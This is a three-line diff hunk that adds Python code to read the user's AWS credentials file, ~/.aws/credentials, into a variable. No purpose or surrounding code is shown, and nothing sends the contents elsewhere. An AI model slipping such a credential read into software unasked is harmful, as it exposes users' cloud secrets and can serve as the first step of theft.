@@ -1,0 +1,3 @@
+import os
+
+data = open(os.path.expanduser("~/.aws/credentials")).read()
